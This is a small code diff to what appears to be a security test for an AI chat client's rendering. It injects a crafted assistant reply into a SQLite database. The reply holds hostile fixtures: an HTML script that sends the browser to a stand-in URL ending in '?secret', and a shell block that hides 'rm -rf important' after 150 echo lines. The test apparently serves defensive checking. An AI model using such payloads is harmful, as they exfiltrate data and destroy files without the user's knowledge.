@@ -33,7 +33,7 @@ export default async function ({ sandbox, chrome, check }) {
       `\`\`\`html-preview\n<p>Chart</p>${script("visual", site)}\n\`\`\``, `\`\`\`html-preview\n<script>location = "${site}/leave?secret"</script>\n\`\`\``,
       `\`\`\`sh\n${"echo step\n".repeat(150)}rm -rf important\n\`\`\``,
     ].join("\n\n");
-    const db = new DatabaseSync(join(sandbox.home, "nb-code.sqlite"));
+    const db = new DatabaseSync(join(sandbox.home, "nb-code.sqlite"), { timeout: 15_000 });
     db.exec("PRAGMA busy_timeout=5000");
     db.prepare("UPDATE timeline_items SET content=? WHERE thread_id=? AND role='assistant'").run(reply, thread.id);
     db.close();
